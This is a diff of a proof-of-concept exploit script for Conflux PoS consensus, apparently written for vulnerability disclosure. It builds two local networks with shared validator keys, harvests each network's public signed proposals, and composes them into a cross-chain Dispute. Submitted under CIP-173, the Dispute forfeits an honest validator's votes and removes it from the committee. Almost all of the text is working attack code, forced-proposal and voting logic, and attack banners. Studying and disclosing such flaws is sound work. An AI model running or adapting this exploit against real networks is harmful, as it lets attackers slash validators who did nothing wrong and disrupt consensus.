@@ -9,16 +9,17 @@
 #   on two chains signs ONE honest Proposal per (epoch, round) on EACH chain.
 #   Both carry valid proposer signatures by that validator, both name the same
 #   author, both share epoch/round, and their block ids differ. The composed
-#   pair therefore satisfies EVERY post-CIP-173 requirement. The victim
-#   equivocates on NEITHER chain.
+#   pair therefore satisfies EVERY post-CIP-173 requirement.
+#   The victim equivocates on NEITHER chain.
 #
 # PHASE 1  Two independent PosState chains. Deterministic, authoritative.
-#          Full impact: verify -> forfeit -> committee -> halt -> fund cycle.
+#          verify -> forfeit -> committee exclusion -> halt -> full fund cycle.
 # PHASE 2  TWO independent 4-node localnets. Harvest PUBLIC blocks from each
-#          while the nodes are RUNNING, compose, submit on chain B.
+#          while the nodes are RUNNING, compose, submit on network B.
 #
-# Usage:  ./poc.sh                  full run
-#         POC_PHASE2=0 ./poc.sh     Phase 1 only
+# Usage:  ./poc.sh                 full run
+#         POC_PHASE2=0 ./poc.sh    Phase 1 only
+#         POC_TRIES=3 ./poc.sh     more fresh networks per stage
 # ============================================================================
 set -euo pipefail
 ROOT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
@@ -37,12 +38,12 @@ grep -q 'pub fn new_proposal' "$BD" || { echo "[!] BlockData::new_proposal not p
 command -v cargo >/dev/null || { echo "ERROR: cargo missing"; exit 1; }
 CRATE_NAME="$(awk -F\" '/^name[[:space:]]*=/{print $2; exit}' "$EXECUTOR_DIR/Cargo.toml" | tr '-' '_')"
 CRATE_NAME="${CRATE_NAME:-executor}"
-echo "[0/7] preflight OK   executor crate = $CRATE_NAME"
+echo "[0/8] preflight OK   executor crate = $CRATE_NAME"
 
 # ---------------------------------------------------------------------------
-# [1/7] Static evidence: no chain binding anywhere in the evidence graph
+# [1/8] Static evidence: no chain binding anywhere in the evidence graph
 # ---------------------------------------------------------------------------
-echo "[1/7] Chain-binding audit..."
+echo "[1/8] Chain-binding audit..."
 {
   set +e +o pipefail
   echo "=== CHAIN-BINDING AUDIT :: $(date -u +%FT%TZ) ==="
@@ -70,9 +71,9 @@ echo "[1/7] Chain-binding audit..."
 echo "      -> $OUT/chain-binding.txt"
 
 # ---------------------------------------------------------------------------
-# [2/7] PHASE 1 — two independent PosState chains (authoritative)
+# [2/8] PHASE 1 — two independent PosState chains (authoritative)
 # ---------------------------------------------------------------------------
-echo "[2/7] Writing Phase 1..."
+echo "[2/8] Writing Phase 1..."
 mkdir -p "$EXECUTOR_DIR/tests"
 cat > "$EXECUTOR_DIR/tests/leadc_poc.rs" <<'RUST_EOF'
 //! ===========================================================================
@@ -402,7 +403,7 @@ RUST_EOF
 sed -i.bak "s/EXECUTOR_CRATE_PLACEHOLDER/${CRATE_NAME}/g" "$EXECUTOR_DIR/tests/leadc_poc.rs"
 rm -f "$EXECUTOR_DIR/tests/leadc_poc.rs.bak"
 
-echo "[3/7] Running Phase 1..."
+echo "[3/8] Running Phase 1..."
 set +e
 ( cd "$EXECUTOR_DIR" && cargo test --release --test leadc_poc -- --nocapture --test-threads=1 ) \
   > "$OUT/phase1.txt" 2>&1
@@ -421,9 +422,9 @@ if [ "$POC_PHASE2" != "1" ]; then
 fi
 
 # ---------------------------------------------------------------------------
-# [4/7] Composer — NO PRIVATE KEY, NO SIGNING. Every API proven by Phase 1.
+# [4/8] Composer — NO PRIVATE KEY, NO SIGNING. Every API proven by Phase 1.
 # ---------------------------------------------------------------------------
-echo "[4/7] Building node binaries + composer..."
+echo "[4/8] Building node binaries + composer..."
 export CARGO_TARGET_DIR="$ROOT_DIR/build"
 cargo build --release --bin conflux --bin pos-genesis-tool 2>&1 | tail -2
 [ -e "$ROOT_DIR/target" ] || ln -s "$ROOT_DIR/build" "$ROOT_DIR/target"
@@ -466,6 +467,12 @@ use diem_types::{
 
 fn strip(s: &str) -> String { s.trim_start_matches("0x").to_string() }
 
+fn addr_hex(a: diem_types::account_address::AccountAddress) -> String {
+    let mut h = String::from("0x");
+    for b in a.as_ref() { h.push_str(&format!("{:02x}", b)); }
+    h
+}
+
 fn payload_for(
     addr: diem_types::account_address::AccountAddress,
     bls: &ConsensusPublicKey, vrf: &ConsensusVRFPublicKey, a: &[u8], b: &[u8],
@@ -478,12 +485,6 @@ fn payload_for(
     })
 }
 
-fn addr_hex(a: diem_types::account_address::AccountAddress) -> String {
-    let mut h = String::from("0x");
-    for b in a.as_ref() { h.push_str(&format!("{:02x}", b)); }
-    h
-}
-
 fn main() {
     let a: Vec<String> = std::env::args().collect();
     if a.len() < 3 {
@@ -493,7 +494,10 @@ fn main() {
     }
     match a[1].as_str() {
         "inspect" => {
-            let raw = hex::decode(strip(&a[2])).expect("hex");
+            let raw = match hex::decode(strip(&a[2])) {
+                Ok(r) => r,
+                Err(e) => { println!("{{\"ok\":false,\"error\":\"{}\"}}", e); return; }
+            };
             match bcs::from_bytes::<Block>(&raw) {
                 Ok(b) => println!("{}", serde_json::json!({
                     "ok": true,
@@ -553,10 +557,13 @@ if [ -f dev-support/requirements.txt ]; then
   uv pip sync dev-support/requirements.txt 2>/dev/null || uv pip install -r dev-support/requirements.txt
 fi
 
+# THE FIX for ModuleNotFoundError: make the suite directory importable.
+export PYTHONPATH="$ROOT_DIR/integration_tests/tests:$ROOT_DIR:${PYTHONPATH:-}"
+
 # ---------------------------------------------------------------------------
-# [5/7] Two-network suite. Harvest runs INSIDE the test: nodes are ALIVE.
+# [5/8] Two-network suite. Harvest runs INSIDE the test: nodes are ALIVE.
 # ---------------------------------------------------------------------------
-echo "[5/7] Writing the two-localnet suite..."
+echo "[5/8] Writing the two-localnet suite..."
 mkdir -p "$ROOT_DIR/integration_tests/tests"
 
 cat > "$ROOT_DIR/integration_tests/tests/leadc_common.py" <<'PY'
@@ -581,13 +588,16 @@ MAX_ATTEMPTS = 70
 STATE = os.path.join(os.environ["ROOT_DIR"], "poc-output-leadc")
 COMPOSER = os.environ["LEADC_COMPOSE"]
 
+# Every RPC shape that could carry a full block. Unknown ones are skipped.
 BLOCK_METHODS = (
     "pos_getBlockByHash",
     "pos_getConsensusBlockByHash",
     "pos_getBlockByHashWithSignatures",
+    "pos_getBlock",
     "test_posGetBlock",
     "test_posGetBlockByHash",
     "test_posGetProposal",
+    "test_posGetBlockData",
 )
 
 
@@ -610,6 +620,7 @@ def tail(path, n=4_000_000):
 
 
 def tips(client):
+    """Real consensus tips of THIS network: {round: hash}."""
     d = {}
     try:
         for x in client.pos_get_consensus_blocks() or []:
@@ -629,7 +640,7 @@ def _walk(o):
 
 
 def _hex_candidates(resp):
-    """Any long hex string in the response is a candidate raw-BCS block."""
+    """Any long hex string in a response is a candidate raw-BCS block."""
     out = []
     for o in _walk(resp):
         for v in o.values():
@@ -651,44 +662,47 @@ def inspect_block(hx):
         return None
 
 
-def harvest(node, client, limit=60):
+def harvest(node, client, limit=80):
     """
     Harvest every readable full Proposal block, keyed by (epoch, round).
-    Returns (index, diagnostics). index: {(epoch, round): {hex, id, author}}.
-    Never fabricates: if no interface exposes the bytes, index is empty and
-    the caller reports the blocker.
+    Returns (index, diagnostics). Never fabricates: if no interface exposes the
+    bytes, index is empty and the caller reports the blocker with diagnostics.
     """
-    diag = {"methods_tried": [], "methods_ok": [], "hashes": 0,
-            "hex_candidates": 0, "decoded": 0, "response_keys": []}
-    hashes = list(dict.fromkeys(tips(client).values()))
+    diag = {"methods_tried": [], "methods_ok": [], "methods_missing": [],
+            "hashes": 0, "hex_candidates": 0, "decoded": 0,
+            "response_keys": [], "sample": None}
+    t = tips(client)
+    hashes = list(dict.fromkeys(t.values()))
     try:
         c = node.test_posGetChosenProposal()
         if isinstance(c, dict) and "hash" in c:
             hashes.append(c["hash"])
+        if diag["sample"] is None:
+            diag["sample"] = json.dumps(c)[:400]
         for o in _walk(c):
             diag["response_keys"] = sorted(set(diag["response_keys"]) | set(o.keys()))
-    except Exception:
-        pass
-    diag["hashes"] = len(hashes)
-
-    index = {}
-    # Direct chosen-proposal payload may itself carry the block.
-    try:
-        c = node.test_posGetChosenProposal()
         for hx in _hex_candidates(c):
             diag["hex_candidates"] += 1
             m = inspect_block(hx)
             if m and m.get("signed"):
                 diag["decoded"] += 1
-                index[(m["epoch"], m["round"])] = {
-                    "hex": hx, "id": m["id"], "author": m["author"]}
-    except Exception:
-        pass
+                yield_index = (m["epoch"], m["round"])
+                diag.setdefault("_direct", {})[str(yield_index)] = hx
+    except Exception as e:
+        diag["chosen_error"] = str(e)[:200]
+    diag["hashes"] = len(hashes)
+
+    index = {}
+    for k, hx in diag.pop("_direct", {}).items():
+        m = inspect_block(hx)
+        if m:
+            index[(m["epoch"], m["round"])] = {
+                "hex": hx, "id": m["id"], "author": m["author"]}
 
     for meth in BLOCK_METHODS:
         f = getattr(node, meth, None)
         if f is None:
-            continue
+            diag["methods_missing"].append(meth); continue
         diag["methods_tried"].append(meth)
         got = 0
         for h in hashes[:limit]:
@@ -696,14 +710,15 @@ def harvest(node, client, limit=60):
                 resp = f(h)
             except Exception:
                 continue
+            if diag["sample"] is None:
+                diag["sample"] = json.dumps(resp)[:400]
             for o in _walk(resp):
                 diag["response_keys"] = sorted(set(diag["response_keys"]) | set(o.keys()))
             for hx in _hex_candidates(resp):
                 diag["hex_candidates"] += 1
                 m = inspect_block(hx)
                 if m and m.get("signed"):
-                    got += 1
-                    diag["decoded"] += 1
+                    got += 1; diag["decoded"] += 1
                     index[(m["epoch"], m["round"])] = {
                         "hex": hx, "id": m["id"], "author": m["author"]}
         if got:
@@ -711,20 +726,48 @@ def harvest(node, client, limit=60):
     return index, diag
 
 
+def form_qc(nodes, client, tree_fn, chosen_fn, rounds=8):
+    """
+    'no QC for parent' means the parent hash has no quorum certificate, so
+    every proposal referencing it is discarded BEFORE the dispute is examined.
+    Force the whole committee to vote the chosen/highest block until it gains
+    a QC. This is the load-bearing step RACE17 ran on every attempt.
+    """
+    voted = 0
+    for _ in range(rounds):
+        by = tree_fn()
+        if not by:
+            client.generate_empty_blocks(4); time.sleep(1); continue
+        c = chosen_fn(nodes[0])
+        target = c["hash"] if isinstance(c, dict) and "hash" in c else by[max(by)]
+        for n in nodes:
+            try:
+                n.test_posForceVoteProposal(target); voted += 1
+            except Exception:
+                pass
+        client.generate_empty_blocks(2)
+        time.sleep(0.4)
+    return voted
+
+
 def force_sweep(nodes, client, payload, target_avail, tree_fn, live_fn,
                 chosen_fn, label, max_attempts=MAX_ATTEMPTS):
-    """RACE17 injection mechanics, unchanged. Substitutes the P2P transport
-    only; every authorization decision runs the real code."""
-    ok = err = 0; samples = []
+    """
+    RACE17 injection recipe, UNCHANGED: wide window of rounds ABOVE the tree
+    top, from EVERY node, EVERY attempt, plus force-voting the chosen proposal
+    each attempt so a QC forms. Substitutes the P2P transport only; every
+    authorization decision runs the real code.
+    """
+    ok = err = 0; samples = []; shots = {}
     for attempt in range(max_attempts):
         if target_avail() == 0:
-            return True, attempt + 1, ok, err
+            return True, attempt + 1, ok, err, shots
         by = tree_fn()
         t0 = time.time()
         while not by and time.time() - t0 < 30:
             time.sleep(1); client.generate_empty_blocks(2); by = tree_fn()
         if not by:
-            return False, attempt + 1, ok, err
+            return False, attempt + 1, ok, err, shots
         ch = chosen_fn(nodes[0])
         if isinstance(ch, dict) and "hash" in ch and "round" in ch:
             by.setdefault(int(ch["round"], 16), ch["hash"])
@@ -736,25 +779,31 @@ def force_sweep(nodes, client, payload, target_avail, tree_fn, live_fn,
             for n in nodes:
                 try:
                     n.test_posForcePropose(hex(r), parent, [payload]); ok += 1
+                    shots[(n.index, r)] = shots.get((n.index, r), 0) + 1
                 except Exception as e:
                     err += 1
                     if len(samples) < 3: samples.append(f"node{n.index} r={r}: {e}")
+        # LOAD-BEARING: all nodes vote node0's chosen block, EVERY attempt.
         c = chosen_fn(nodes[0])
         if isinstance(c, dict) and "hash" in c:
             for n in nodes:
                 try: n.test_posForceVoteProposal(c["hash"])
                 except Exception: pass
         client.generate_empty_blocks(2)
+        if target_avail() == 0:
+            return True, attempt + 1, ok, err, shots
         if (attempt + 1) % 10 == 0:
             print(f"    {label} attempt {attempt+1} ok={ok} err={err} "
-                  f"available={target_avail()}", flush=True)
+                  f"tree_h={h} available={target_avail()}", flush=True)
         time.sleep(0.1)
-    return target_avail() == 0, max_attempts, ok, err
+    return target_avail() == 0, max_attempts, ok, err, shots
 PY
 
 cat > "$ROOT_DIR/integration_tests/tests/test_leadc_net_a.py" <<'PY'
 """LEAD C — NETWORK A. Independent 4-node localnet. Harvest only, no attack."""
-import os, json, pytest
+import os, sys, json, pytest
+# pytest does not add this directory to sys.path; bootstrap it explicitly.
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 from integration_tests.test_framework.framework_templates import DefaultPoSFramework
 from integration_tests.test_framework.util import wait_until, connect_sample_nodes, sync_blocks
 from integration_tests.test_framework.mininode import start_p2p_connection
@@ -798,22 +847,24 @@ def test_net_a(network):
         "keyset": keyset(infos),
         "validators": [{"bls_key": v["bls_key"], "vrf_key": v["vrf_key"]} for v in infos],
         "epoch": int(client.pos_status()["epoch"], 0),
-        "tips": tips(client),
+        "tips": {str(k): v for k, v in tips(client).items()},
         "blocks": [{"epoch": k[0], "round": k[1], **v} for k, v in sorted(index.items())],
         "harvest_diag": diag,
     }
     json.dump(rec, open(os.path.join(STATE, "netA.json"), "w"), indent=1)
 
-    print(f"  tmpdir           : {tmp}")
-    print(f"  validators       : {len(infos)}")
-    print(f"  epoch            : {rec['epoch']}")
-    print(f"  tree hashes      : {diag['hashes']}")
-    print(f"  methods tried    : {diag['methods_tried']}")
-    print(f"  methods OK       : {diag['methods_ok']}")
-    print(f"  hex candidates   : {diag['hex_candidates']}")
-    print(f"  decoded blocks   : {diag['decoded']}")
-    print(f"  response keys    : {diag['response_keys'][:25]}")
-    print(f"  usable (E,R) keys: {sorted(index.keys())[:12]}")
+    print(f"  tmpdir            : {tmp}")
+    print(f"  validators        : {len(infos)}")
+    print(f"  epoch             : {rec['epoch']}")
+    print(f"  tree hashes       : {diag['hashes']}")
+    print(f"  methods tried     : {diag['methods_tried']}")
+    print(f"  methods OK        : {diag['methods_ok']}")
+    print(f"  methods missing   : {diag['methods_missing']}")
+    print(f"  hex candidates    : {diag['hex_candidates']}")
+    print(f"  decoded blocks    : {diag['decoded']}")
+    print(f"  response keys     : {diag['response_keys'][:25]}")
+    print(f"  sample response   : {diag['sample']}")
+    print(f"  usable (E,R) keys : {sorted(index.keys())[:15]}")
     if index:
         print("  HARVEST OK — real signed public blocks obtained from network A.")
     else:
@@ -827,12 +878,13 @@ LEAD C — NETWORK B. Second independent 4-node localnet with the SAME validator
 keys (operator key reuse). One PUBLIC Proposal from each network is composed
 into a single Dispute and submitted here, with CIP-173 ACTIVE.
 """
-import os, re, json, shutil, subprocess, time, datetime, pytest
+import os, sys, re, json, shutil, subprocess, time, datetime, pytest
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 from integration_tests.test_framework.framework_templates import DefaultPoSFramework
 from integration_tests.test_framework.util import wait_until, connect_sample_nodes, sync_blocks
 from integration_tests.test_framework.mininode import start_p2p_connection
-from leadc_common import (net_info, keyset, harvest, tips, force_sweep, tail,
-                          STATE, COMPOSER)
+from leadc_common import (net_info, keyset, harvest, tips, force_sweep, form_qc,
+                          tail, STATE, COMPOSER)
 
 CIP = os.environ.get("POC_CIP173", "0")
 A = json.load(open(os.path.join(STATE, "netA.json")))
@@ -912,26 +964,37 @@ def test_net_b(network):
                        netA_decoded=len(A["blocks"]), netB_decoded=diag_b["decoded"],
                        netA_methods=A["harvest_diag"]["methods_tried"],
                        netB_methods=diag_b["methods_tried"],
+                       netB_missing=diag_b["methods_missing"],
                        response_keys=diag_b["response_keys"][:25],
+                       sample=diag_b["sample"],
                        note="no RPC exposes full BCS Proposal bytes on this checkout")
 
-    # Find a (epoch, round) present on BOTH chains with distinct block ids.
+    # Find a (epoch, round) present on BOTH chains, same author, distinct ids.
     idx_a = {(b["epoch"], b["round"]): b for b in A["blocks"]}
     common = [k for k in sorted(idx_a) if k in index_b
               and idx_a[k]["id"] != index_b[k]["id"]
-              and idx_a[k]["author"] == index_b[k]["author"]
-              and idx_a[k]["author"] is not None]
+              and idx_a[k]["author"] is not None
+              and idx_a[k]["author"] == index_b[k]["author"]]
     if not common:
         return blocked("no-overlapping-epoch-round",
-                       netA_keys=sorted(idx_a)[:10], netB_keys=sorted(index_b)[:10])
+                       netA_keys=sorted(idx_a)[:15], netB_keys=sorted(index_b)[:15])
     key = common[0]
     ba, bb = idx_a[key], index_b[key]
-    victim_key = next(v for v in infos
-                      if v["bls_key"].replace("0x", "").lower()
-                      == A["validators"][0]["bls_key"].replace("0x", "").lower())
+    author = ba["author"].replace("0x", "").lower()
+    vk = None
+    for v in infos:
+        # The victim's registry keys are the ones whose NodeID address matches.
+        r = subprocess.run([COMPOSER, "pair", v["bls_key"], v["vrf_key"],
+                            ba["hex"], bb["hex"]], capture_output=True, text=True)
+        if r.returncode == 0:
+            g = json.loads(r.stdout.strip())
+            if g["address"].replace("0x", "").lower() == author:
+                vk = v; break
+    if vk is None:
+        return blocked("author-key-not-in-genesis", author=author)
 
     banner("COMPOSE — two PUBLIC blocks, one from each live network. No victim key.")
-    r = subprocess.run([COMPOSER, "pair", victim_key["bls_key"], victim_key["vrf_key"],
+    r = subprocess.run([COMPOSER, "pair", vk["bls_key"], vk["vrf_key"],
                         ba["hex"], bb["hex"]], capture_output=True, text=True)
     if r.returncode != 0:
         return blocked("compose-failed", stderr=r.stderr.strip()[:400])
@@ -944,32 +1007,54 @@ def test_net_b(network):
     print("  signatures        : genuine, made by the victim on each chain")
     print("  attacker key material used: NONE")
 
-    addrs = [victim]
     banner("BEFORE EXPLOIT — network B")
-    before = {a: acct(a) for a in addrs}
-    for a in addrs:
-        print(f"  {a[:20]}.. availableVotes={int(before[a]['availableVotes'],0)}")
+    v_before = avail(victim)
+    print(f"  victim availableVotes = {v_before}")
     cb = committee()
     print(f"  committee members={len(cb['nodes'])} total_power={int(cb['totalVotingPower'],0)}")
-    v_before = avail(victim); assert v_before > 0
+    others_before = {}
+    for v in infos:
+        rr = subprocess.run([COMPOSER, "pair", v["bls_key"], v["vrf_key"],
+                             ba["hex"], bb["hex"]], capture_output=True, text=True)
+        if rr.returncode == 0:
+            a = json.loads(rr.stdout.strip())["address"]
+            if a != victim:
+                try: others_before[a] = avail(a)
+                except Exception: pass
+    for a, n in others_before.items():
+        print(f"  {a[:20]}.. availableVotes={n}")
+    assert v_before > 0
 
     banner("ATTACK — one ordinary Dispute transaction, CIP-173 ACTIVE")
-    landed, att, ok, err = force_sweep(
+    voted = form_qc(nodes, client, lambda: tips(client), chosen)
+    print(f"  QC bootstrap: force_vote calls={voted}", flush=True)
+    landed, att, ok, err, shots = force_sweep(
         nodes, client, payload, lambda: avail(victim),
         lambda: tips(client), live, chosen, "netB")
     ing, blk = counts()
+    noqc = tail(poslog).count("no QC for parent")
     print(f"\n  force_propose OK={ok} ERR={err} attempts={att}")
-    print(f"  dispute_ingress={ing} dispute_in_block={blk}")
+    print(f"  distinct (node,round) pairs={len(shots)}")
+    print(f"  dispute_ingress={ing} dispute_in_block={blk}  'no QC for parent'={noqc}")
     if not landed:
         copy_logs("-noland")
+        if blk == 0:
+            print("  >>> Payload NEVER entered a block: DELIVERY failure, not a")
+            print("      rejection by verify_dispute. The finding is untested here.")
         assert False, "composed cross-chain dispute never committed — see logs"
 
     banner("AFTER EXPLOIT — network B")
     print(f"  victim availableVotes : {v_before} -> {avail(victim)}")
     assert avail(victim) == 0
-    print("  >>> ACCEPTED with CIP-173 ACTIVE.")
+    collateral = [a for a, n in others_before.items() if avail(a) != n]
+    for a, n in others_before.items():
+        tag = "   <-- COLLATERAL" if a in collateral else ""
+        print(f"  {a[:20]}.. {n} -> {avail(a)}{tag}")
+    assert not collateral, f"collateral change on {collateral} — re-run"
+    print("\n  >>> ACCEPTED with CIP-173 ACTIVE.")
     print("  >>> The victim signed ONE proposal per round on EACH network.")
     print("  >>> It equivocated on NEITHER. The pair was composed across chains.")
+    print("  >>> Attribution: ONLY the targeted validator changed.")
 
     banner("IMPACT — victim excluded from the next-term committee")
     ep0 = int(client.pos_status()["epoch"], 0)
@@ -984,6 +1069,7 @@ def test_net_b(network):
     present = victim.replace("0x", "").lower() in json.dumps(ca).lower()
     print(f"  victim present in committee: {present}")
     assert not present, "victim re-elected despite the dispute"
+    print("  >>> IMPACT CONFIRMED on a live network.")
 
     banner("NEGATIVE CONTROL — single-chain pair (identical block ids)")
     try:
@@ -998,7 +1084,8 @@ def test_net_b(network):
 
     copy_logs()
     json.dump({"passed": True, "epoch": g["epoch"], "round": g["round"],
-               "block_a": g["block_a"], "block_b": g["block_b"]},
+               "block_a": g["block_a"], "block_b": g["block_b"],
+               "force_propose": ok, "dispute_in_block": blk},
               open(os.path.join(outdir, "phase2-status.json"), "w"))
 
     banner("RESULT")
@@ -1006,17 +1093,19 @@ def test_net_b(network):
     print("  Two PUBLIC Proposals harvested while both networks were RUNNING.")
     print("  Zero victim key material used by the attacker.")
     print("  Composed Dispute ACCEPTED on network B with CIP-173 ACTIVE.")
-    print("  Victim excluded from the next-term committee.")
+    print("  Victim excluded from the next-term committee; clean attribution.")
     print("  Full fund-lock cycle and halt escalation proven in Phase 1.")
     print("  RESULT: LEAD C CONFIRMED ON TWO LIVE NETWORKS\n", flush=True)
 PY
 
 python -c "from integration_tests.test_framework.util import wait_until, connect_sample_nodes, sync_blocks" \
   || { echo "ERROR: framework imports unavailable"; exit 1; }
-echo "      suite written"
+python -c "import sys; sys.path.insert(0,'$ROOT_DIR/integration_tests/tests'); import leadc_common" \
+  || { echo "ERROR: leadc_common not importable"; exit 1; }
+echo "      suite written (import path self-check passed)"
 
 # ---------------------------------------------------------------------------
-# [6/7] Run network A, then network B
+# [6/8] + [7/8] Run network A, then network B
 # ---------------------------------------------------------------------------
 run_net() {
   local label="$1" test="$2" tries="$3" i log rc
@@ -1024,11 +1113,12 @@ run_net() {
     log="$OUT/$label-attempt-$i.txt"
     echo ""; echo "--- $label attempt $i/$tries  (log: $log) ---"
     set +e
-    POC_CIP173=0 pytest -q -s "$ROOT_DIR/integration_tests/tests/$test" \
+    POC_CIP173=0 PYTHONPATH="$ROOT_DIR/integration_tests/tests:$ROOT_DIR:${PYTHONPATH:-}" \
+      pytest -q -s "$ROOT_DIR/integration_tests/tests/$test" \
       --tb=short --conflux-nocleanup > "$log" 2>&1
     rc=$?
     set -e
-    grep -E "NETWORK|genesis keys|methods |hex candidates|decoded blocks|usable|HARVEST|EVIDENCE|COMPOSE|chain A block|chain B block|BEFORE|AFTER|force_propose OK=|dispute_ingress=|committee|present in committee|BLOCKED|reason:|RESULT|AssertionError|^error" \
+    grep -E "NETWORK|genesis keys|methods |hex candidates|decoded blocks|usable|HARVEST|COMPOSE|chain A block|chain B block|BEFORE|AFTER|QC bootstrap|force_propose OK=|dispute_ingress=|no QC for parent|committee|present in committee|IMPACT|BLOCKED|reason:|RESULT|AssertionError|ModuleNotFoundError|^error" \
       "$log" | sed 's/^/    /' || true
     if [ "$rc" -eq 0 ]; then
       echo "    >>> $label PASS on attempt $i"
@@ -1039,16 +1129,19 @@ run_net() {
   return 1
 }
 
-echo "[6/7] NETWORK A (harvest)..."
+echo "[6/8] NETWORK A (harvest)..."
 A_OK=0; run_net "netA" "test_leadc_net_a.py" "$POC_TRIES" && A_OK=1 || true
 B_OK=0
 if [ "$A_OK" -eq 1 ]; then
-  echo ""; echo "[7/7] NETWORK B (compose + attack + impact)..."
+  echo ""; echo "[7/8] NETWORK B (compose + attack + impact)..."
   run_net "netB" "test_leadc_net_b.py" "$POC_TRIES" && B_OK=1 || true
 else
-  echo "[7/7] NETWORK B skipped: network A did not complete"
+  echo "[7/8] NETWORK B skipped: network A did not complete"
 fi
 
+# ---------------------------------------------------------------------------
+# [8/8] Verdict
+# ---------------------------------------------------------------------------
 echo ""
 echo "=================================================================="
 echo " FINAL VERDICT"
